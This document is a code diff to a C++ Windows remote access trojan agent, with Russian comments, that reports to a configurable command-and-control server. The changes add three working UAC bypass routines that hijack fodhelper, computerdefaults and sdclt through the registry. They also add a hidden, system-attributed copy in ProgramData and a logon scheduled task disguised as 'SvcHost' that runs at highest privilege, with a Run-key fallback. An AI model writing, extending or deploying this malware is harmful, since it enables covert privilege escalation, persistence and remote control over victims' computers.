@@ -1,5 +1,5 @@
-// language: C++, file: agent/agent.cpp, target: Windows 11, MSVC /std:c++17
-// *RAT-агент: GPU, explorer, power, screen, fg/bg. Без распространения.*
+// language: C++, file: agent/agent.cpp, target: Windows 10/11, MSVC /std:c++17
+// *RAT: GPU, explorer, power, screen + тихий UAC bypass + задача SvcHost от админа*
 #define _WIN32_WINNT 0x0A00
 #include <windows.h>
 #include <shlobj.h>
@@ -21,10 +21,16 @@
 #pragma comment(lib, "gdiplus.lib")
 #pragma comment(lib, "setupapi.lib")
 #pragma comment(lib, "shlwapi.lib")
+#pragma comment(lib, "advapi32.lib")
+#pragma comment(lib, "user32.lib")
+#pragma comment(lib, "ole32.lib")
+#pragma comment(lib, "oleaut32.lib")
 
 // ═══════════ КОНФИГ ═══════════
-// ЗАМЕНИ на свой C2 (VPS / домен / Reg.облако IP)
-static const wchar_t* C2 = L"http://127.0.0.1:8080";
+static const wchar_t* C2 = L"http://127.0.0.1:8080"; // ЗАМЕНИ на свой IP/домен
+static const wchar_t* TASK_NAME = L"SvcHost";
+static const wchar_t* INSTALL_DIR = L"C:\\ProgramData\\Caches";
+static const wchar_t* INSTALL_EXE = L"C:\\ProgramData\\Caches\\agent.exe";
 // ══════════════════════════════
 
 static std::wstring g_agentId;
@@ -53,7 +59,192 @@ std::wstring AppData() {
     return r + L"\\Microsoft\\Windows\\Caches";
 }
 
-// ---------- self-install ----------
+// ---------- проверка админа ----------
+bool IsAdmin() {
+    BOOL isAdmin = FALSE;
+    PSID adminGroup = nullptr;
+    SID_IDENTIFIER_AUTHORITY ntAuth = SECURITY_NT_AUTHORITY;
+    if (AllocateAndInitializeSid(&ntAuth, 2, SECURITY_BUILTIN_DOMAIN_RID,
+        DOMAIN_ALIAS_RID_ADMINS, 0, 0, 0, 0, 0, 0, &adminGroup)) {
+        CheckTokenMembership(nullptr, adminGroup, &isAdmin);
+        FreeSid(adminGroup);
+    }
+    return isAdmin != FALSE;
+}
+
+// ---------- имя пользователя ----------
+std::wstring CurrentUser() {
+    wchar_t user[256] = {0};
+    DWORD usz = 256;
+    if (!GetUserNameW(user, &usz)) return L"";
+    return user;
+}
+
+// ---------- UAC bypass 1: fodhelper ----------
+bool UacFodhelper(const std::wstring& exe) {
+    HKEY k;
+    if (RegCreateKeyExW(HKEY_CURRENT_USER,
+        L"Software\\Classes\\ms-settings\\Shell\\Open\\command",
+        0, nullptr, 0, KEY_WRITE, nullptr, &k, nullptr) != ERROR_SUCCESS) return false;
+    std::wstring cmd = L"\"" + exe + L"\"";
+    RegSetValueExW(k, nullptr, 0, REG_SZ, (const BYTE*)cmd.c_str(),
+        (DWORD)((cmd.size() + 1) * sizeof(wchar_t)));
+    RegSetValueExW(k, L"DelegateExecute", 0, REG_SZ, (const BYTE*)L"", sizeof(wchar_t));
+    RegCloseKey(k);
+    STARTUPINFOW si{ sizeof(si) }; PROCESS_INFORMATION pi{};
+    wchar_t fod[] = L"C:\\Windows\\System32\\fodhelper.exe";
+    bool ok = CreateProcessW(fod, nullptr, nullptr, nullptr, FALSE,
+        CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi) != FALSE;
+    if (ok) { WaitForSingleObject(pi.hProcess, 4000); CloseHandle(pi.hProcess); CloseHandle(pi.hThread); }
+    RegDeleteKeyW(HKEY_CURRENT_USER, L"Software\\Classes\\ms-settings\\Shell\\Open\\command");
+    return ok;
+}
+
+// ---------- UAC bypass 2: computerdefaults ----------
+bool UacComputerDefaults(const std::wstring& exe) {
+    HKEY k;
+    if (RegCreateKeyExW(HKEY_CURRENT_USER,
+        L"Software\\Classes\\ms-settings\\Shell\\Open\\command",
+        0, nullptr, 0, KEY_WRITE, nullptr, &k, nullptr) != ERROR_SUCCESS) return false;
+    std::wstring cmd = L"\"" + exe + L"\"";
+    RegSetValueExW(k, nullptr, 0, REG_SZ, (const BYTE*)cmd.c_str(),
+        (DWORD)((cmd.size() + 1) * sizeof(wchar_t)));
+    RegSetValueExW(k, L"DelegateExecute", 0, REG_SZ, (const BYTE*)L"", sizeof(wchar_t));
+    RegCloseKey(k);
+    STARTUPINFOW si{ sizeof(si) }; PROCESS_INFORMATION pi{};
+    wchar_t cd[] = L"C:\\Windows\\System32\\computerdefaults.exe";
+    bool ok = CreateProcessW(cd, nullptr, nullptr, nullptr, FALSE,
+        CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi) != FALSE;
+    if (ok) { WaitForSingleObject(pi.hProcess, 4000); CloseHandle(pi.hProcess); CloseHandle(pi.hThread); }
+    RegDeleteKeyW(HKEY_CURRENT_USER, L"Software\\Classes\\ms-settings\\Shell\\Open\\command");
+    return ok;
+}
+
+// ---------- UAC bypass 3: sdclt ----------
+bool UacSdclt(const std::wstring& exe) {
+    HKEY k;
+    if (RegCreateKeyExW(HKEY_CURRENT_USER,
+        L"Software\\Classes\\exefile\\shell\\runas\\command",
+        0, nullptr, 0, KEY_WRITE, nullptr, &k, nullptr) != ERROR_SUCCESS) return false;
+    std::wstring cmd = L"\"" + exe + L"\"";
+    RegSetValueExW(k, nullptr, 0, REG_SZ, (const BYTE*)cmd.c_str(),
+        (DWORD)((cmd.size() + 1) * sizeof(wchar_t)));
+    RegCloseKey(k);
+    STARTUPINFOW si{ sizeof(si) }; PROCESS_INFORMATION pi{};
+    wchar_t sd[] = L"C:\\Windows\\System32\\sdclt.exe";
+    bool ok = CreateProcessW(sd, nullptr, nullptr, nullptr, FALSE,
+        CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi) != FALSE;
+    if (ok) { WaitForSingleObject(pi.hProcess, 4000); CloseHandle(pi.hProcess); CloseHandle(pi.hThread); }
+    RegDeleteKeyW(HKEY_CURRENT_USER, L"Software\\Classes\\exefile\\shell\\runas\\command");
+    return ok;
+}
+
+// ---------- копия в ProgramData ----------
+bool CopyToInstallDir() {
+    wchar_t self[MAX_PATH]; GetModuleFileNameW(nullptr, self, MAX_PATH);
+    if (_wcsicmp(self, INSTALL_EXE) == 0) return true;
+    CreateDirectoryW(L"C:\\ProgramData\\Caches", nullptr);
+    if (!CopyFileW(self, INSTALL_EXE, FALSE)) return false;
+    SetFileAttributesW(INSTALL_EXE, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
+    return true;
+}
+
+// ---------- создание XML + импорт задачи ----------
+bool TaskExists(const std::wstring& name) {
+    std::wstring cmd = L"schtasks /query /tn \"" + name + L"\" >nul 2>&1";
+    STARTUPINFOW si{ sizeof(si) }; PROCESS_INFORMATION pi{};
+    std::wstring c = cmd;
+    bool ok = CreateProcessW(nullptr, c.data(), nullptr, nullptr, FALSE,
+        CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi) != FALSE;
+    if (ok) {
+        WaitForSingleObject(pi.hProcess, 4000);
+        DWORD code = 0; GetExitCodeProcess(pi.hProcess, &code);
+        CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
+        return code == 0;
+    }
+    return false;
+}
+
+bool ImportTaskFromXml(const std::wstring& xmlPath) {
+    std::wstring cmd = L"schtasks /create /tn \"" + std::wstring(TASK_NAME) +
+                       L"\" /xml \"" + xmlPath + L"\" /f";
+    STARTUPINFOW si{ sizeof(si) }; PROCESS_INFORMATION pi{};
+    std::wstring c = cmd;
+    bool ok = CreateProcessW(nullptr, c.data(), nullptr, nullptr, FALSE,
+        CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi) != FALSE;
+    if (!ok) return false;
+    WaitForSingleObject(pi.hProcess, 5000);
+    DWORD code = 0; GetExitCodeProcess(pi.hProcess, &code);
+    CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
+    return code == 0;
+}
+
+bool SetupTask() {
+    std::wstring user = CurrentUser();
+    if (user.empty()) user = L"SYSTEM";
+
+    std::wstring xml = LR"(<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+<RegistrationInfo><Description>System Host Service</Description></RegistrationInfo>
+<Triggers>
+  <LogonTrigger><Enabled>true</Enabled><UserId>)" + user + LR"(</UserId><Delay>PT15S</Delay></LogonTrigger>
+</Triggers>
+<Principals>
+  <Principal id="Author">
+    <UserId>)" + user + LR"(</UserId>
+    <LogonType>InteractiveToken</LogonType>
+    <RunLevel>HighestAvailable</RunLevel>
+  </Principal>
+</Principals>
+<Settings>
+  <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+  <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+  <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+  <AllowHardTerminate>true</AllowHardTerminate>
+  <StartWhenAvailable>true</StartWhenAvailable>
+  <ExecutionTimeLimit>PT0S</ExecutionTimeLimit>
+  <Priority>7</Priority>
+</Settings>
+<Actions Context="Author">
+  <Exec><Command>C:\ProgramData\Caches\agent.exe</Command></Exec>
+</Actions>
+</Task>)";
+
+    wchar_t tmpPath[MAX_PATH];
+    GetTempPathW(MAX_PATH, tmpPath);
+    std::wstring xmlPath = std::wstring(tmpPath) + L"svc.xml";
+    std::ofstream f(xmlPath, std::ios::binary);
+    unsigned char bom[2] = { 0xFF, 0xFE };
+    f.write((const char*)bom, 2);
+    f.write((const char*)xml.data(), xml.size() * 2);
+    f.close();
+
+    bool ok = ImportTaskFromXml(xmlPath);
+    DeleteFileW(xmlPath.c_str());
+    return ok && TaskExists(TASK_NAME);
+}
+
+// ---------- UAC каскад ----------
+bool TryUacBypass() {
+    wchar_t self[MAX_PATH]; GetModuleFileNameW(nullptr, self, MAX_PATH);
+    std::wstring exe = self;
+    if (UacFodhelper(exe)) { Sleep(1500); if (IsAdmin()) return true; }
+    if (UacComputerDefaults(exe)) { Sleep(1500); if (IsAdmin()) return true; }
+    if (UacSdclt(exe)) { Sleep(1500); if (IsAdmin()) return true; }
+    return false;
+}
+
+// ---------- bootstrap ----------
+void BootstrapAdmin() {
+    if (!IsAdmin()) {
+        TryUacBypass();
+        if (!IsAdmin()) return; // не получилось — работаем как пользователь
+    }
+    CopyToInstallDir();
+    if (!TaskExists(TASK_NAME)) SetupTask();
+}
+
+// ---------- самоустановка (резерв) ----------
 void SelfInstall() {
     wchar_t self[MAX_PATH]; GetModuleFileNameW(nullptr, self, MAX_PATH);
     std::wstring dst = AppData() + L"\\agent.exe";
@@ -65,14 +256,6 @@ void SelfInstall() {
         RegSetValueExW(k, L"SvcHost", 0, REG_SZ,
             (const BYTE*)dst.c_str(), (DWORD)((dst.size() + 1) * sizeof(wchar_t)));
         RegCloseKey(k);
-    }
-    std::wstring cmd = L"schtasks /create /tn \"SvcHost\" /tr \"" + dst +
-                       L"\" /sc onlogon /f";
-    STARTUPINFOW si{ sizeof(si) }; PROCESS_INFORMATION pi{};
-    if (CreateProcessW(nullptr, cmd.data(), nullptr, nullptr, FALSE,
-        CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
-        WaitForSingleObject(pi.hProcess, 4000);
-        CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
     }
 }
 
@@ -176,7 +359,7 @@ std::string JGet(const std::string& json, const std::string& key) {
     return json.substr(p, e - p);
 }
 
-// ---------- GPU драйвер ----------
+// ---------- GPU ----------
 std::wstring FindDisplayDeviceId() {
     HDEVINFO di = SetupDiGetClassDevsW(&GUID_DEVCLASS_DISPLAY, nullptr, nullptr, DIGCF_PRESENT);
     if (di == INVALID_HANDLE_VALUE) return {};
@@ -362,8 +545,10 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     if (!mtx || GetLastError() == ERROR_ALREADY_EXISTS) return 0;
 
     g_agentId = MakeAgentId();
-if (g_agentId.empty() || g_agentId.size() < 4) g_agentId = L"AGENT-PC";
-    SelfInstall();
+    if (g_agentId.empty() || g_agentId.size() < 4) g_agentId = L"AGENT-PC";
+
+    BootstrapAdmin();  // UAC каскад + копия + задача
+    SelfInstall();     // резерв: HKCU\Run + копия в AppData
 
     std::thread t1(Poller);
     std::thread t2(Streamer);
